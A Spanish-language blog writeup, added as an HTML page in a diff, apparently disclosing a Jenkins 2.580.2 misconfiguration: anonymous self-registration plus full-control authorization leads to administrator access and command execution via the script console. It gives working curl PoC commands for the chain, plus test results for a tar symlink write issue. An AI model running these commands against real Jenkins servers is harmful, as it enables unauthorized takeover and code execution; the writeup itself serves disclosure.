@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="es" dir="ltr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Jenkins 2.580.2: auto-registro anónimo → administrador → RCE | tty503</title>
+<meta name="description" content="Writeup técnico de Jenkins 2.580.2 con allowsSignup=true y FullControlOnceLoggedInAuthorizationStrategy: auto-registro anónimo, consola de scripts /scriptText y K01 FilePath.readFromTar. Condiciones no-default y límites." />
+<meta name="author" content="Christian Márquez (tty503)" />
+<meta name="robots" content="index, follow" />
+<link rel="canonical" href="https://tty503.com/es/blog/jenkins-2-580-self-registration-rce.html" />
+<link rel="icon" href="/favicon.svg" type="image/svg+xml" />
+<link rel="stylesheet" href="assets/blog.css" />
+<meta property="og:type" content="article" />
+<meta property="og:site_name" content="tty503" />
+<meta property="og:locale" content="es_VE" />
+<meta property="og:title" content="Jenkins 2.580.2: auto-registro anónimo → administrador → RCE" />
+<meta property="og:description" content="allowsSignup + FullControl → consola de scripts. Condiciones no-default, PoC y K01 symlink en agentes." />
+<meta property="og:url" content="https://tty503.com/es/blog/jenkins-2-580-self-registration-rce.html" />
+<meta name="twitter:card" content="summary" />
+<meta name="twitter:site" content="@tty_503" />
+</head>
+<body>
+<div class="fx grain" aria-hidden="true"></div>
+<div class="fx scanlines" aria-hidden="true"></div>
+<div class="fx vignette" aria-hidden="true"></div>
+<div class="page">
+  <header class="topbar">
+    <div><span class="prompt">tty503@blog:~$</span> <span class="white">cat jenkins.md</span></div>
+    <div class="right">
+      <nav class="langs" aria-label="Idiomas">
+        <a href="/es/" title="Español">es</a>
+        <span class="sep" aria-hidden="true">/</span>
+        <a href="/es/blog/" aria-current="page" title="Bitácora">blog</a>
+      </nav>
+      <span class="cursor" aria-hidden="true">█</span>
+    </div>
+  </header>
+
+  <main class="article">
+    <p class="kicker">writeup · Jenkins · no-default</p>
+    <h1>Jenkins 2.580.2: auto-registro anónimo → administrador → RCE</h1>
+    <p class="meta2">Publicado 2026-12-30 · caso de 2026-11-05 · tty503</p>
+
+    <div class="note">
+      <strong>Condición no-default:</strong> este caso exige que el administrador haya activado
+      <code>allowsSignup=true</code> y la estrategia
+      <code>FullControlOnceLoggedInAuthorizationStrategy</code> (“usuarios autenticados pueden todo”).
+      El asistente de configuración por defecto es más restrictivo y el auto-registro está deshabilitado de fábrica
+      desde 2019. Se documenta como debilidad de configuración, no como fallo de código de Jenkins.
+    </div>
+
+    <h2>Cadena</h2>
+    <ol>
+      <li><strong>Auto-registro anónimo:</strong> con <code>allowsSignup=true</code>, cualquier visitante crea una cuenta en <code>/securityRealm/createAccount</code> sin invitación.</li>
+      <li><strong>Control total:</strong> <code>FullControlOnceLoggedInAuthorizationStrategy</code> concede <code>Overall/Administer</code> a todo usuario autenticado. La cuenta nueva hereda control de administrador.</li>
+      <li><strong>Ejecución:</strong> en la consola de scripts (<code>/scriptText</code>) se ejecuta Groovy en el JVM del controlador; un <code>ProcessBuilder</code> lanza comandos del sistema como el usuario del servicio (canario, <code>id</code>).</li>
+    </ol>
+
+    <h2>Reproducción mínima</h2>
+<pre><code># 1) cuenta anonima (allowsSignup=true)
+curl -s -c jar -X POST http://jenkins:8080/securityRealm/createAccount \
+  --data-urlencode 'fullname=test' \
+  --data-urlencode 'username=test' \
+  --data-urlencode 'password=testtest' \
+  --data-urlencode 'password2=testtest' \
+  --data-urlencode 'email=test@example.invalid' \
+  --data-urlencode 'json={"username":"test","password1":"testtest","password2":"testtest","email":"test@example.invalid","fullname":"test"}' -i
+
+# 2) login
+curl -s -c jar -b jar -X POST http://jenkins:8080/j_spring_security_check \
+  --data-urlencode 'j_username=test' --data-urlencode 'j_password=testtest' --data-urlencode 'from=/' -i
+
+# 3) consola de scripts (credential ya valida)
+curl -s -b jar -X POST http://jenkins:8080/scriptText \
+  --data-urlencode 'script=println(["id"].execute().text)'</code></pre>
+    <p><strong>Resultado:</strong> salida del comando del sistema en la respuesta, con el usuario del proceso Jenkins
+       (<code>www-data</code>/<code>jenkins</code> según instalación). El mismo patrón permite lectura de
+       <code>/var/jenkins_home</code>, credenciales y despliegue de builds arbitrarios.</p>
+
+    <h2>K01 — <code>FilePath.readFromTar</code> escribe fuera de la base de extracción</h2>
+    <p>
+      Un segundo hallazgo del mismo trabajo: <code>hudson.FilePath.readFromTar</code> omite las comprobaciones
+      de symlink cuando corre en un JVM que no es el del controlador. Un tar con la entrada <code>d</code>
+      (symlink absoluto) seguida de <code>d/pwned.txt</code> escribe el fichero en el destino del symlink,
+      fuera de la base de extracción.
+    </p>
+    <table>
+      <tr><th>Prueba</th><th>Resultado</th></tr>
+      <tr><td><code>run1</code> / <code>run2</code></td><td><code>JENKINS_JVM=false</code>, <code>RESULT=WRITTEN</code>, <code>CANARY=PRESENT</code> (<code>K01-CANARY run1 3554</code>, <code>run2 5056</code>)</td></tr>
+      <tr><td>Negativo <code>neg-flag</code></td><td><code>ALLOW_UNTAR_SYMLINK_RESOLUTION=false</code> → <code>RESULT=BLOCKED</code>, <code>CANARY=ABSENT</code></td></tr>
+      <tr><td>Negativo <code>neg-controller</code></td><td><code>JENKINS_JVM=true</code> → <code>RESULT=BLOCKED</code>, <code>CANARY=ABSENT</code></td></tr>
+      <tr><td>Cleanup</td><td><code>rc=0</code>; fuente sin cambios (<code>FilePath.java</code> sha256 <code>d70f8b6a…</code>)</td></tr>
+    </table>
+    <p><strong>Límites de K01:</strong> no es pre-auth; no cruza de agente a controlador (el controlador bloquea el
+       mismo tar); no demuestra una frontera de privilegios porque un build ya ejecuta código en el agente; no se
+       conectó un <code>inbound-agent</code> real (se ejecutó la rama exacta
+       <code>JenkinsJVM.isJenkinsJVM()==false</code> con el WAR <code>2.590-SNAPSHOT</code>).</p>
+
+    <h2>Cronología</h2>
+    <table>
+      <tr><th>Fecha</th><th>Evento</th></tr>
+      <tr><td>2026-11-05</td><td>PoC del auto-registro y consola; medición de K01</td></tr>
+      <tr><td>2026-11-06</td><td>Paquete enviado al programa de divulgación</td></tr>
+      <tr><td>2026-11-10</td><td>Reenvío del paquete a otra vía; sin triage</td></tr>
+      <tr><td>2026-11-11</td><td>Revisión CVD: cerrado como comportamiento documentado y no-default</td></tr>
+      <tr><td>2026-12-30</td><td>Publicación técnica</td></tr>
+    </table>
+
+    <h2>Qué NO demuestra</h2>
+    <ul>
+      <li>No afecta una instalación con los valores por defecto del asistente (signup deshabilitado, estrategia restrictiva).</li>
+      <li>No es pre-auth RCE en configuración de fábrica.</li>
+      <li>K01 no cruza la frontera agente→controlador ni se probó con un agente real.</li>
+      <li>No se probó en versiones anteriores a 2.580.2 / WAR 2.590-SNAPSHOT.</li>
+    </ul>
+
+    <p><a class="back" href="/es/blog/">&larr; índice del blog</a></p>
+  </main>
+
+  <footer class="page-footer">
+    <p class="small">tty503 · Christian Márquez · <a href="/es/">tty503.com/es</a> · <a href="/pgp/tty503.asc">PGP</a></p>
+  </footer>
+</div>
+</body>
+</html>
